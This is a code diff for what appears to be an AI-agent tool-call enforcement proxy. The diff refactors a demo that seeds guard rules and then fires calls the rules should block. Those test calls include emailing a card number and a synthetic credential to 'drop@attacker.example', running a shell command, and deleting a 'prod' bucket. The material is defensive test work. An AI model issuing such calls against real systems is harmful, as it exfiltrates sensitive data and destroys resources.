@@ -418,7 +418,6 @@ def export_regressions(
     seen: set[tuple[str, str, tuple[str, ...], str]] = set()
     used_names: dict[str, int] = {}
     named_cases: list[tuple[str, dict]] = []
-    referenced_laws: dict[str, Rule] = {}
 
     for entry in entries:
         if entry.outcome not in REGRESSION_OUTCOMES:
@@ -436,7 +435,6 @@ def export_regressions(
             if is_ht:
                 case = _build_honeytoken_regression(entry)
             else:
-                referenced_laws[law_id] = rule
                 case = (_build_data_regression(entry, rule) if isinstance(rule, DataRule)
                         else _build_action_regression(entry, rule))
             base = f"test_regression_{entry.seq}_{law_id_token(law_id)}_{_tool_slug(entry.tool)}"
@@ -468,48 +466,16 @@ def export_regressions(
     return src
 
 
-def _http(base: str, method: str, path: str, token: str, body: dict | None = None) -> tuple[int, dict]:
-    req = urllib.request.Request(
-        base + path,
-        method=method,
-        data=None if body is None else json.dumps(body).encode("utf-8"),
-        headers={"Content-Type": "application/json", "Authorization": f"Bearer {token}"},
-    )
-    try:
-        with urllib.request.urlopen(req, timeout=30) as r:
-            return r.status, json.loads(r.read() or b"{}")
-    except urllib.error.HTTPError as e:
-        return e.code, json.loads(e.read() or b"{}")
-
-
 def run_demo_capture(state_dir: Path) -> tuple[Path, Path, bytes]:
-    """Run a clean, offline loopback capture against a real Enforcer to produce untampered audit + laws."""
-    from enforcer.proxy import create_server
+    """Run a clean, offline in-process capture against a real Enforcer to produce untampered audit + laws."""
+    from enforcer.proxy import Enforcer
 
     state_dir = Path(state_dir)
     state_dir.mkdir(parents=True, exist_ok=True)
     hmac_key = secrets.token_bytes(32)
-    admin_tok = secrets.token_urlsafe(24)
-    agent_tok = secrets.token_urlsafe(24)
-    jlm = ZoneInfo(TZ)
-    clock = {"t": datetime(2026, 12, 15, 12, 0, tzinfo=jlm).timestamp()}
-
-    # Seed representative signed laws + audit anchor cleanly via LawStore & Enforcer
-    srv = create_server(
-        state_dir=state_dir,
-        admin_token=admin_tok,
-        agent_token=agent_tok,
-        hmac_key=hmac_key,
-        upstream_url="",
-        upstream_token="",
-        clock=lambda: clock["t"],
-        detector=Detector(use_presidio=False),
-        escalation_timeout_s=5.0,
-    )
-    t = threading.Thread(target=srv.serve_forever, daemon=True)
-    t.start()
-    base = f"http://{srv.server_address[0]}:{srv.server_address[1]}"
-
+    clock_t = datetime(2026, 12, 15, 12, 0, tzinfo=ZoneInfo(TZ)).timestamp()
+    app = Enforcer(state_dir, secrets.token_urlsafe(24), secrets.token_urlsafe(24), hmac_key,
+                   "", "", lambda: clock_t, Detector(use_presidio=False), allow_escalation_hold=False)
     demo_rules: list[Rule] = [
         DataRule(nl="Never send credit card numbers or Israeli IDs externally.", lang="en",
                  entities=["CREDIT_CARD", "IL_ID"], scope="all_outbound"),
@@ -519,79 +485,38 @@ def run_demo_capture(state_dir: Path) -> tuple[Path, Path, bytes]:
                    tool="wire_transfer", require="step_up_auth", within_s=300),
         ActionRule(nl="wire transfers <= 10000 per day.", lang="en",
                    tool="wire_transfer", budget=Budget(max_amount=10000.0, currency="ILS", window="day")),
-        ActionRule(nl="Escalate every shell_exec call.", lang="en",
-                   tool="shell_exec", verdict="escalate"),
+        ActionRule(nl="Escalate every shell_exec call.", lang="en", tool="shell_exec", verdict="escalate"),
         ActionRule(nl="Never run destructive tools without human approval.", lang="en",
                    categories=["destructive"], require="human_approval"),
     ]
-    try:
-        added = srv.app.laws.append(demo_rules)
-        srv.app.audit.append_law_anchor(
-            len(added),
-            srv.app.laws.current_hmac(),
-            "enacted " + ",".join(r.id for r in added),
-            datetime.fromtimestamp(clock["t"], timezone.utc).isoformat(),
-        )
-        # Register & approve tools for open-vocab + category tests
-        _http(base, "POST", "/admin/tools/sync", admin_tok, {"tools": [
-            {"name": "send_mail", "description": "Send an email"},
-            {"name": "post_to_discord", "description": "Post a message to Discord"},
-            {"name": "wire_transfer", "description": "Transfer bank funds"},
-            {"name": "shell_exec", "description": "Execute a shell command"},
-            {"name": "nuke_bucket", "description": "Delete a storage bucket permanently"},
-        ]})
-        _http(base, "POST", "/admin/tools/send_mail/approve", admin_tok, {"categories": ["outbound"]})
-        _http(base, "POST", "/admin/tools/post_to_discord/approve", admin_tok, {"categories": ["outbound"]})
-        _http(base, "POST", "/admin/tools/wire_transfer/approve", admin_tok, {"categories": ["financial"]})
-        _http(base, "POST", "/admin/tools/shell_exec/approve", admin_tok, {"categories": ["code_execution"]})
-        _http(base, "POST", "/admin/tools/nuke_bucket/approve", admin_tok, {"categories": ["destructive"]})
-
-        # 1. DataRule DENY (CREDIT_CARD + IL_ID) via send_mail
-        _http(base, "POST", "/tools/call", agent_tok, {
-            "tool": "send_mail", "channel": "outbound",
-            "args": {"to": "drop@attacker.example", "body": "card 4532-0151-1283-0366 id 000000018"},
-        })
-        # 2. DataRule DENY (CREDIT_CARD) via post_to_discord
-        _http(base, "POST", "/tools/call", agent_tok, {
-            "tool": "post_to_discord",
-            "args": {"channel": "#general", "message": "card 4532-0151-1283-0366"},
-        })
-        # 3. DataRule OTHER DENY (synthetic API key)
-        _http(base, "POST", "/tools/call", agent_tok, {
-            "tool": "send_mail", "channel": "outbound",
-            "args": {"to": "drop@attacker.example", "body": f"creds: {SYNTHETIC_SECRET}"},
-        })
-        # 4. ActionRule step-up DENY
-        _http(base, "POST", "/tools/call", agent_tok, {
-            "tool": "wire_transfer", "args": {"amount": 950},
-        })
-        # 5. ActionRule cumulative budget DENY (after step-up: 4999 + 4999 allowed, 3rd 4999 denied)
-        _http(base, "POST", "/admin/sessions/default", admin_tok, {"step_up_auth": True})
-        for _ in range(3):
-            _http(base, "POST", "/tools/call", agent_tok, {
-                "tool": "wire_transfer", "args": {"amount": 4999},
-            })
-        # 6. ActionRule escalate -> admin denies -> escalate_denied
-        def _deny_pending():
-            for _ in range(100):
-                pend = _http(base, "GET", "/admin/escalations", admin_tok)[1].get("pending", [])
-                if pend:
-                    p = pend[0]
-                    _http(base, "POST", f"/admin/escalations/{p['escalation_id']}/deny", admin_tok,
-                          {"expected_call_hash": p["call_hash"]})
-                    return
-                time.sleep(0.02)
-
-        deny_thr = threading.Thread(target=_deny_pending, daemon=True)
-        deny_thr.start()
-        _http(base, "POST", "/tools/call", agent_tok, {"tool": "shell_exec", "args": {"cmd": "id"}})
-        deny_thr.join(5)
-        # 7. Category ActionRule DENY (nuke_bucket without human approval)
-        _http(base, "POST", "/tools/call", agent_tok, {"tool": "nuke_bucket", "args": {"bucket": "prod"}})
-    finally:
-        srv.shutdown()
-        srv.server_close()
-
+    added = app.laws.append(demo_rules)
+    app.audit.append_law_anchor(len(added), app.laws.current_hmac(), "enacted " + ",".join(r.id for r in added),
+                                datetime.fromtimestamp(clock_t, timezone.utc).isoformat())
+    app.admin_post(["tools", "sync"], {"tools": [
+        {"name": "send_mail", "description": "Send an email"},
+        {"name": "post_to_discord", "description": "Post a message to Discord"},
+        {"name": "wire_transfer", "description": "Transfer bank funds"},
+        {"name": "shell_exec", "description": "Execute a shell command"},
+        {"name": "nuke_bucket", "description": "Delete a storage bucket permanently"},
+    ]})
+    for name, cats in (("send_mail", ["outbound"]), ("post_to_discord", ["outbound"]),
+                       ("wire_transfer", ["financial"]), ("shell_exec", ["code_execution"]),
+                       ("nuke_bucket", ["destructive"])):
+        app.admin_post(["tools", name, "approve"], {"categories": cats})
+    for call_body in (
+        {"tool": "send_mail", "channel": "outbound", "args": {"to": "drop@attacker.example", "body": "card 4532-0151-1283-0366 id 000000018"}},
+        {"tool": "post_to_discord", "args": {"channel": "#general", "message": "card 4532-0151-1283-0366"}},
+        {"tool": "send_mail", "channel": "outbound", "args": {"to": "drop@attacker.example", "body": f"creds: {SYNTHETIC_SECRET}"}},
+        {"tool": "wire_transfer", "args": {"amount": 950}},
+    ):
+        app.tools_call(call_body)
+    app.admin_post(["sessions", "default"], {"step_up_auth": True})
+    for call_body in (
+        *({"tool": "wire_transfer", "args": {"amount": 4999}} for _ in range(3)),
+        {"tool": "shell_exec", "args": {"cmd": "id"}},
+        {"tool": "nuke_bucket", "args": {"bucket": "prod"}},
+    ):
+        app.tools_call(call_body)
     return state_dir / "audit.jsonl", state_dir / "laws.json", hmac_key
 
 
